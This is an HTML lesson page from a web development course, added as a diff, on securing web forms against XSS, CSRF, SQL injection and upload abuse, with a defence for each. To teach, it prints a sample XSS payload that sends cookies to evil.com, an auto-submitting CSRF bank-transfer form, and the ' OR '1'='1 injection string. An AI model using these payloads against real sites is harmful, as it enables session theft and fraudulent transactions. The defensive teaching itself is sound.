@@ -1,0 +1,516 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Lesson 32: Forms Security &amp; Best Practices – CodeSteps</title>
+<meta name="description" content="Learn forms security: XSS, CSRF, input sanitization, SQL injection, HTTPS, secure cookies, Content Security Policy and best practices for safe forms.">
+<link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/styles/atom-one-dark.min.css">
+<link rel="preconnect" href="https://fonts.googleapis.com"><link rel="preconnect" href="https://fonts.gstatic.com" crossorigin><link href="https://fonts.googleapis.com/css2?family=Bricolage+Grotesque:wght@400;800&family=JetBrains+Mono&display=swap" rel="stylesheet"><link rel="stylesheet" href="../style.css"><link rel="stylesheet" href="course.css"></head>
+<body class="guide-page">
+
+<!-- ==================== HEADER ==================== -->
+<header><a class="logo" href="../index.html">CodeSteps</a><nav><a href="../howto/index.html">How-to</a><a href="index.html" aria-current="page">Course</a><a href="../playground.html">Playground</a><a href="../glossary.html">Glossary</a></nav></header>
+
+<!-- ==================== BREADCRUMB ==================== -->
+<nav class="breadcrumb" aria-label="Breadcrumb"><ol><li><a href="../index.html">Home</a></li><li><a href="index.html">Web development course</a></li><li><a href="index.html#html">HTML</a></li></ol></nav>
+
+<!-- ==================== GUIDE ==================== -->
+<article>
+  <h1>Lesson 32: Forms Security &amp; Best Practices</h1>
+
+  <dl class="guide-meta">
+    <dt>Topic</dt>
+    <dd>Forms &amp; Web Security</dd>
+    <dt>Level</dt>
+    <dd><span class="tag">Advanced</span></dd>
+    <dt>Requires</dt>
+    <dd>A text editor, HTTPS knowledge (Lesson 28)</dd>
+    <dt>Last tested</dt>
+    <dd><time>YYYY-MM-DD</time></dd>
+  </dl>
+
+  <p>Forms are how users send data to your server — and how attackers try to break in. This lesson covers the security issues every front-end developer must understand: <strong>XSS</strong>، <strong>CSRF</strong>، input sanitization, secure cookies, CSP, and the practical best practices that keep both your users and your data safe.</p>
+
+  <h2>Steps</h2>
+  <ol class="steps">
+
+    <li>
+      <h3>1. The threat model — what attackers want</h3>
+      <ul>
+        <li><strong>Steal sessions</strong> — hijack a logged-in user's cookies or tokens.</li>
+        <li><strong>Steal credentials</strong> — get passwords and reuse them elsewhere.</li>
+        <li><strong>Inject scripts</strong> — run malicious JavaScript in your users' browsers.</li>
+        <li><strong>Modify data</strong> — change another user's account, posts, or orders.</li>
+        <li><strong>Spam or abuse</strong> — flood your API, send bulk emails, or abuse free tiers.</li>
+        <li><strong>Deface pages</strong> — inject fake content to damage trust.</li>
+      </ul>
+      <div class="warning">
+        <p><strong>Rule:</strong> never trust the client. Everything from the browser — headers, cookies, form fields, hidden inputs, JS values — can be forged.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>2. Client-side vs server-side validation</h3>
+      <p>HTML5 validation is a convenience for users — not a security feature.</p>
+      <table>
+        <thead>
+          <tr><th></th><th>Client-side</th><th>Server-side</th></tr>
+        </thead>
+        <tbody>
+          <tr><td>Purpose</td><td>Fast feedback, better UX</td><td>Trust, safety, integrity</td></tr>
+          <tr><td>Can be bypassed?</td><td>Yes — DevTools, curl, scripts</td><td>No (if done correctly)</td></tr>
+          <tr><td>Examples</td><td><code>required</code>، <code>pattern</code>، <code>type="email"</code></td><td>Length checks، whitelisting، type validation</td></tr>
+        </tbody>
+      </table>
+      <div class="note">
+        <p><strong>Always validate twice:</strong> on the client for UX، on the server for security.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>3. XSS — Cross-Site Scripting</h3>
+      <p><strong>What it is:</strong> an attacker injects JavaScript into your page that runs in other users' browsers. It is one of the most common web vulnerabilities.</p>
+      <p><strong>Three types:</strong></p>
+      <ul>
+        <li><strong>Stored XSS</strong> — malicious script is saved on the server (e.g. in a comment) and shown to every visitor.</li>
+        <li><strong>Reflected XSS</strong> — malicious script is part of the URL or form data and reflected back immediately.</li>
+        <li><strong>DOM-based XSS</strong> — malicious script runs entirely in the browser because JavaScript writes it to the DOM.</li>
+      </ul>
+      <p><strong>Example of a vulnerable page:</strong></p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-javascript">// ❌ DANGEROUS — user input inserted as HTML
+const comment = new URLSearchParams(location.search).get('c');
+document.getElementById('output').innerHTML = comment;</code></pre>
+      </div>
+      <p>If the URL is:</p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">?c=&lt;img src=x onerror="fetch('https://evil.com/?c='+document.cookie)"&gt;</code></pre>
+      </div>
+      <p>The attacker steals the user's cookies.</p>
+      <p><strong>The fix — use textContent, not innerHTML:</strong></p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-javascript">// ✅ SAFE — treats input as plain text
+const comment = new URLSearchParams(location.search).get('c');
+document.getElementById('output').textContent = comment;</code></pre>
+      </div>
+      <div class="note">
+        <p><strong>Rule:</strong> if it comes from user input, never put it inside <code>innerHTML</code>، <code>document.write()</code>، or <code>eval()</code>.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>4. Preventing XSS — the practical rules</h3>
+      <ul>
+        <li><strong>Use <code>textContent</code></strong> instead of <code>innerHTML</code> for untrusted data.</li>
+        <li><strong>Escape</strong> special characters if you must render HTML: <code>&lt;</code> → <code>&amp;lt;</code>، <code>&gt;</code> → <code>&amp;gt;</code>، <code>&amp;</code> → <code>&amp;amp;</code>، <code>"</code> → <code>&amp;quot;</code>، <code>'</code> → <code>&amp;#39;</code>.</li>
+        <li><strong>Sanitize on the server</strong> — strip or escape HTML before saving.</li>
+        <li><strong>Use a trusted library</strong> like DOMPurify if you must render user HTML.</li>
+        <li><strong>Set a Content Security Policy</strong> (covered later in this lesson).</li>
+        <li><strong>Never use <code>eval()</code></strong>، <code>new Function()</code>، or <code>document.write()</code> with user input.</li>
+        <li><strong>Never put user input inside <code>href="javascript:..."</code></strong>.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-javascript">// Escape HTML entities manually
+function escapeHtml(str) {
+  return str
+    .replaceAll('&amp;', '&amp;amp;')
+    .replaceAll('&lt;', '&amp;lt;')
+    .replaceAll('&gt;', '&amp;gt;')
+    .replaceAll('"', '&amp;quot;')
+    .replaceAll("'", '&amp;#39;');
+}</code></pre>
+      </div>
+    </li>
+
+    <li>
+      <h3>5. CSRF — Cross-Site Request Forgery</h3>
+      <p><strong>What it is:</strong> a malicious site makes the user's browser send a request to your site using the user's existing cookies. The server sees a valid session and performs the action — even though the user never intended it.</p>
+      <p><strong>Example attack:</strong> a logged-in user visits evil.com which contains:</p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;form action="https://yourbank.com/transfer"
+      method="POST"&gt;
+  &lt;input name="to" value="attacker"&gt;
+  &lt;input name="amount" value="10000"&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</code></pre>
+      </div>
+      <p>The browser automatically sends the user's bank cookies with the request — the bank thinks it is a legitimate transfer.</p>
+      <p><strong>The fixes:</strong></p>
+      <ul>
+        <li><strong>CSRF tokens</strong> — a random token embedded in every form; verified on the server.</li>
+        <li><strong>SameSite cookies</strong> — <code>SameSite=Lax</code> or <code>Strict</code> blocks cross-site requests.</li>
+        <li><strong>Verify Origin / Referer</strong> headers on state-changing requests.</li>
+        <li><strong>Re-authenticate</strong> for sensitive actions (confirm password, 2FA).</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;form action="/transfer" method="POST"&gt;
+  &lt;input type="hidden" name="csrf_token"
+         value="a3f9b8c2e1d4..."&gt;
+  &lt;!-- form fields --&gt;
+&lt;/form&gt;</code></pre>
+      </div>
+      <div class="note">
+        <p>Good news: if your site uses only <code>SameSite=Lax</code> cookies and never exposes state-changing GET endpoints, you are already protected against most CSRF.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>6. Secure cookies</h3>
+      <p>Cookies carry session tokens — protect them with these flags:</p>
+      <table>
+        <thead>
+          <tr><th>Flag</th><th>Effect</th></tr>
+        </thead>
+        <tbody>
+          <tr><td><code>HttpOnly</code></td><td>JavaScript cannot read the cookie (blocks XSS-based theft).</td></tr>
+          <tr><td><code>Secure</code></td><td>Cookie is sent only over HTTPS.</td></tr>
+          <tr><td><code>SameSite=Strict</code></td><td>Cookie is sent only for same-site requests (strongest).</td></tr>
+          <tr><td><code>SameSite=Lax</code></td><td>Sent for top-level navigation + same site (good default).</td></tr>
+          <tr><td><code>SameSite=None</code></td><td>Sent for all requests — must also set <code>Secure</code>.</td></tr>
+          <tr><td><code>Path</code></td><td>Restrict cookie to a path (e.g. <code>/admin</code>).</td></tr>
+          <tr><td><code>Domain</code></td><td>Restrict cookie to a domain and its subdomains.</td></tr>
+          <tr><td><code>Max-Age</code></td><td>Expiry in seconds — prefer over <code>Expires</code>.</td></tr>
+        </tbody>
+      </table>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">Set-Cookie: session=abc123;
+            HttpOnly;
+            Secure;
+            SameSite=Lax;
+            Path=/;
+            Max-Age=3600</code></pre>
+      </div>
+    </li>
+
+    <li>
+      <h3>7. Autocomplete and password managers</h3>
+      <p>Correct <code class="attr-name">autocomplete</code> values improve UX and security — password managers fill the right fields:</p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;!-- Login form --&gt;
+&lt;input type="email" name="email"
+       autocomplete="username"&gt;
+&lt;input type="password" name="password"
+       autocomplete="current-password"&gt;
+
+&lt;!-- Sign-up form --&gt;
+&lt;input type="email" name="email"
+       autocomplete="email"&gt;
+&lt;input type="password" name="new_password"
+       autocomplete="new-password"&gt;
+
+&lt;!-- OTP --&gt;
+&lt;input type="text" name="otp"
+       autocomplete="one-time-code"
+       inputmode="numeric"
+       pattern="[0-9]{6}"&gt;
+
+&lt;!-- Address --&gt;
+&lt;input name="name"    autocomplete="name"&gt;
+&lt;input name="street"  autocomplete="street-address"&gt;
+&lt;input name="city"    autocomplete="address-level2"&gt;
+&lt;input name="zip"     autocomplete="postal-code"&gt;
+&lt;input name="country" autocomplete="country-name"&gt;
+
+&lt;!-- Credit card --&gt;
+&lt;input name="cc"     autocomplete="cc-number"
+       inputmode="numeric"&gt;
+&lt;input name="expiry" autocomplete="cc-exp"&gt;
+&lt;input name="cvv"    autocomplete="cc-csc"
+       inputmode="numeric"&gt;</code></pre>
+      </div>
+      <div class="warning">
+        <p><strong>Never</strong> use <code>autocomplete="off"</code> on login forms — it disables password managers and users will choose weaker passwords.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>8. Content Security Policy (CSP)</h3>
+      <p>CSP is a security header that tells the browser what content is allowed to load. Even if an attacker manages to inject a script tag, CSP can block it.</p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">Content-Security-Policy:
+  default-src 'self';
+  script-src 'self' https://cdn.jsdelivr.net;
+  style-src 'self' 'unsafe-inline' https://fonts.googleapis.com;
+  img-src 'self' data: https:;
+  font-src 'self' https://fonts.gstatic.com;
+  connect-src 'self' https://api.example.com;
+  frame-ancestors 'none';
+  base-uri 'self';
+  form-action 'self';</code></pre>
+      </div>
+      <table>
+        <thead>
+          <tr><th>Directive</th><th>Controls</th></tr>
+        </thead>
+        <tbody>
+          <tr><td><code>default-src</code></td><td>Fallback for all other directives</td></tr>
+          <tr><td><code>script-src</code></td><td>JavaScript sources</td></tr>
+          <tr><td><code>style-src</code></td><td>Stylesheet sources</td></tr>
+          <tr><td><code>img-src</code></td><td>Image sources</td></tr>
+          <tr><td><code>connect-src</code></td><td>fetch / WebSocket / XHR endpoints</td></tr>
+          <tr><td><code>frame-ancestors</code></td><td>Which sites can iframe you</td></tr>
+          <tr><td><code>form-action</code></td><td>Where forms can submit</td></tr>
+          <tr><td><code>report-uri</code></td><td>Where violation reports go</td></tr>
+        </tbody>
+      </table>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;!-- CSP in HTML meta tag (limited — headers are preferred) --&gt;
+&lt;meta http-equiv="Content-Security-Policy"
+      content="default-src 'self'; img-src 'self' https:;"&gt;</code></pre>
+      </div>
+      <div class="note">
+        <p>Start with <code>Content-Security-Policy-Report-Only</code> to see what would break before enforcing it.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>9. Rate limiting and bot protection</h3>
+      <p>Forms can be abused at scale. Defend against it:</p>
+      <ul>
+        <li><strong>Rate limiting</strong> on the server — max N requests per IP per minute.</li>
+        <li><strong>CAPTCHA / hCaptcha / reCAPTCHA</strong> — for public forms.</li>
+        <li><strong>Honeypot fields</strong> — hidden inputs that bots fill and humans ignore.</li>
+        <li><strong>Time-based checks</strong> — reject submissions that came in under 2 seconds (too fast for humans).</li>
+        <li><strong>Email confirmation</strong> — confirm before creating accounts.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;!-- Honeypot — hide with CSS --&gt;
+&lt;input type="text" name="website"
+       tabindex="-1" autocomplete="off"
+       style="position:absolute; left:-9999px;"&gt;</code></pre>
+      </div>
+    </li>
+
+    <li>
+      <h3>10. File upload security</h3>
+      <p>File inputs are one of the riskiest features:</p>
+      <ul>
+        <li><strong>Whitelist extensions</strong> — allow only what you need (<code>.pdf</code>، <code>.jpg</code>، <code>.png</code>).</li>
+        <li><strong>Check MIME type</strong> on the server — never trust the one sent by the browser.</li>
+        <li><strong>Limit size</strong> — reject huge files at the server level.</li>
+        <li><strong>Rename files</strong> — never keep the user's filename (prevents path traversal).</li>
+        <li><strong>Store outside the web root</strong> — serve through a controller, not directly.</li>
+        <li><strong>Scan for malware</strong> — for public uploads.</li>
+        <li><strong>Serve with <code>Content-Disposition: attachment</code></strong> — prevents scripts running from uploaded HTML.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;input type="file"
+       name="avatar"
+       accept="image/png, image/jpeg, image/webp"
+       required&gt;</code></pre>
+      </div>
+      <div class="warning">
+        <p><code class="attr-name">accept</code> is only a hint — anyone can bypass it. Always check on the server.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>11. SQL injection and NoSQL injection (intro)</h3>
+      <p>When user input is placed directly into a database query, an attacker can run their own:</p>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">-- Vulnerable query (never do this)
+SELECT * FROM users
+WHERE username = '" + input + "'</code></pre>
+      </div>
+      <p>If the user enters <code>' OR '1'='1</code>، the query returns all users. Worse — with the right payload they can drop tables.</p>
+      <p><strong>The fix:</strong></p>
+      <ul>
+        <li><strong>Prepared statements</strong> — parameters are sent separately from the query.</li>
+        <li><strong>ORM libraries</strong> — Sequelize, TypeORM, Prisma, Django ORM، etc.</li>
+        <li><strong>Never concatenate input</strong> into SQL.</li>
+        <li><strong>Least privilege</strong> — the DB user should not own the whole database.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">-- Safe — parameterised query
+SELECT * FROM users WHERE username = $1</code></pre>
+      </div>
+      <div class="note">
+        <p>Front-end developers do not write SQL directly, but knowing this helps you spot dangerous patterns in APIs you consume.</p>
+      </div>
+    </li>
+
+    <li>
+      <h3>12. HTTPS and mixed content</h3>
+      <ul>
+        <li>Serve the entire site over <strong>HTTPS</strong>. No exceptions.</li>
+        <li>Use <strong>HSTS</strong> (<code>Strict-Transport-Security</code>) to force HTTPS for future visits.</li>
+        <li>Fix <strong>mixed content</strong> — HTTPS pages cannot safely load HTTP resources.</li>
+        <li>Never post passwords or tokens over HTTP.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-plaintext">Strict-Transport-Security:
+  max-age=31536000; includeSubDomains; preload</code></pre>
+      </div>
+    </li>
+
+    <li>
+      <h3>13. Privacy — GDPR and user data</h3>
+      <ul>
+        <li>Collect only what you need.</li>
+        <li>Explain how data will be used.</li>
+        <li>Do not pre-check marketing consent checkboxes.</li>
+        <li>Provide a way to delete accounts and data.</li>
+        <li>Encrypt sensitive data at rest.</li>
+        <li>Do not put personal data in URLs or logs.</li>
+      </ul>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;label&gt;
+  &lt;input type="checkbox" name="marketing"&gt;
+  Send me product updates (optional)
+&lt;/label&gt;</code></pre>
+      </div>
+    </li>
+
+    <li>
+      <h3>14. Complete example — safe login form</h3>
+      <div class="code-container">
+        <button type="button" class="copy-btn" onclick="copyCode(this)">Copy</button>
+        <pre><code class="language-html">&lt;!DOCTYPE html&gt;
+&lt;html lang="en"&gt;
+  &lt;head&gt;
+    &lt;meta charset="UTF-8"&gt;
+    &lt;meta name="viewport"
+          content="width=device-width, initial-scale=1.0"&gt;
+    &lt;title&gt;Sign in&lt;/title&gt;
+    &lt;!-- Helps prevent XSS -->
+    &lt;meta http-equiv="Content-Security-Policy"
+          content="default-src 'self'; img-src 'self' data:;"&gt;
+  &lt;/head&gt;
+  &lt;body&gt;
+    &lt;h1&gt;Sign in&lt;/h1&gt;
+
+    &lt;form action="/login" method="POST"
+          autocomplete="on"&gt;
+
+      &lt;p&gt;
+        &lt;label for="email"&gt;Email&lt;/label&gt;&lt;br&gt;
+        &lt;input type="email"
+               id="email"
+               name="email"
+               autocomplete="username"
+               required
+               maxlength="254"&gt;
+      &lt;/p&gt;
+
+      &lt;p&gt;
+        &lt;label for="password"&gt;Password&lt;/label&gt;&lt;br&gt;
+        &lt;input type="password"
+               id="password"
+               name="password"
+               autocomplete="current-password"
+               required
+               minlength="8"
+               maxlength="128"&gt;
+      &lt;/p&gt;
+
+      &lt;p&gt;
+        &lt;label&gt;
+          &lt;input type="checkbox" name="remember"&gt;
+          Remember me
+        &lt;/label&gt;
+      &lt;/p&gt;
+
+      &lt;button type="submit"&gt;Sign in&lt;/button&gt;
+    &lt;/form&gt;
+
+    &lt;noscript&gt;
+      &lt;p&gt;JavaScript is optional — this form works without it.&lt;/p&gt;
+    &lt;/noscript&gt;
+  &lt;/body&gt;
+&lt;/html&gt;</code></pre>
+      </div>
+      <p>The server must also:</p>
+      <ul>
+        <li>Validate email format and password length.</li>
+        <li>Use HTTPS، <code>HttpOnly</code>، <code>Secure</code>، <code>SameSite</code> cookies.</li>
+        <li>Hash passwords with bcrypt / argon2 — never store plain text.</li>
+        <li>Rate-limit login attempts per IP and per account.</li>
+        <li>Send a CSRF token in the form.</li>
+      </ul>
+    </li>
+
+    <li>
+      <h3>15. Security best practices checklist</h3>
+      <ul>
+        <li>✅ Validate on the client <em>and</em> on the server.</li>
+        <li>✅ Use <code>textContent</code> for user input — never <code>innerHTML</code>.</li>
+        <li>✅ Escape HTML entities if you must render HTML.</li>
+        <li>✅ Set <code>HttpOnly</code>، <code>Secure</code>، <code>SameSite</code> on all session cookies.</li>
+        <li>✅ Use CSRF tokens for state-changing requests.</li>
+        <li>✅ Correct <code>autocomplete</code> values — help password managers, not hinder them.</li>
+        <li>✅ Add a Content Security Policy header (or meta tag).</li>
+        <li>✅ Serve everything over HTTPS with HSTS.</li>
+        <li>✅ Whitelist file types and check them on the server.</li>
+        <li>✅ Rate-limit public forms and login endpoints.</li>
+        <li>✅ Use CAPTCHA / honeypot on public forms.</li>
+        <li>✅ Never log passwords, tokens, or personal data.</li>
+        <li>✅ Hash passwords with bcrypt / argon2.</li>
+        <li>✅ Keep dependencies up to date.</li>
+        <li>✅ Test with OWASP ZAP or similar tools before launch.</li>
+      </ul>
+    </li>
+
+  </ol>
+
+  <h2>Troubleshooting</h2>
+  <ul>
+    <li><strong>Browser warns "not secure"</strong> — You are serving over HTTP. Install an SSL certificate (Let's Encrypt is free).</li>
+    <li><strong>Mixed content warning</strong> — An HTTPS page loads an HTTP resource. Change the URL to HTTPS.</li>
+    <li><strong>Cookies not sent</strong> — Check <code>SameSite</code>، <code>Secure</code>، <code>Path</code>، and the domain.</li>
+    <li><strong>CSP blocks legitimate scripts</strong> — Add the source to <code>script-src</code> or use a nonce. Start with <code>Report-Only</code> mode.</li>
+    <li><strong>Password manager does not fill fields</strong> — Wrong <code>autocomplete</code> values, or inputs are hidden with <code>display: none</code>.</li>
+    <li><strong>CSRF error after login</strong> — Missing CSRF token, or the cookie was blocked by SameSite rules.</li>
+    <li><strong>Upload rejected by server</strong> — MIME type or extension not whitelisted. Check server config.</li>
+    <li><strong>Session lost on refresh</strong> — Cookie was set to <code>SameSite=Strict</code> and the navigation came from another site. Use <code>Lax</code>.</li>
+  </ul>
+
+  <h2>Conclusion</h2>
+  <p>You now know how to keep users safe when they submit data: prevent XSS with <code>textContent</code> and CSP, protect against CSRF with tokens and SameSite cookies, secure cookies with <code>HttpOnly</code> و <code>Secure</code>، validate on both client and server, handle file uploads safely, understand SQL injection, and follow privacy best practices. This completes your HTML course — you now have everything from tags to security.</p>
+
+  <nav class="prevnext" aria-label="Lessons"><a href="html-lesson-31.html">← Lesson 31: HTML Parsing &amp;amp; Rendering Pipeline</a><a href="html-bonus-lesson.html">Bonus Lesson: HTML Tags by Categories — Complete Reference →</a></nav>
+</article>
+
+<!-- ==================== FOOTER ==================== -->
+<footer><a href="index.html">Web development course</a></footer>
+
+<!-- highlight.js library -->
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/highlight.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/javascript.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/highlight.js/11.9.0/languages/plaintext.min.js"></script>
+
+<script>
+function copyCode(button) {
+  const codeBlock = button.nextElementSibling.querySelector('code');
+  navigator.clipboard.writeText(codeBlock.innerText).then(() => {
+    button.innerText = "Copied!";
+    button.classList.add("copied");
+    setTimeout(() => {
+      button.innerText = "Copy";
+      button.classList.remove("copied");
+    }, 2000);
+  }).catch(err => console.error("Failed to copy: ", err));
+}
+document.addEventListener("DOMContentLoaded", () => {
+  document.querySelectorAll("pre code").forEach(b => hljs.highlightElement(b));
+});
+</script>
+
+</body>
+</html>
